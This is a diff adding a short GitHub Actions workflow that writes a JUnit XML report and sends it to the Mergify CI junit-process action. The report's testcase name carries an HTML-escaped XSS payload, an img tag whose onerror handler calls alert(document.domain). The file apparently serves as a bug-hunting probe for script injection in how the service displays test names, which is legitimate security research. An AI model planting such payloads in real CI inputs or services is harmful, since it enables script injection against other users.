@@ -1,0 +1,27 @@
+name: te-test
+on: workflow_dispatch
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  te:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: make junit
+        run: |
+          cat > junit.xml <<'XML'
+          <?xml version="1.0" encoding="UTF-8"?>
+          <testsuites>
+            <testsuite name="huntsuite" tests="1" failures="1">
+              <testcase classname="com.example.Hunt" name="&lt;img src=x onerror=alert(document.domain)&gt;">
+                <failure message="hunt failure">stack</failure>
+              </testcase>
+            </testsuite>
+          </testsuites>
+          XML
+          cat junit.xml
+      - uses: Mergifyio/gha-mergify-ci@v31
+        with:
+          action: junit-process
+          report_path: "junit.xml"
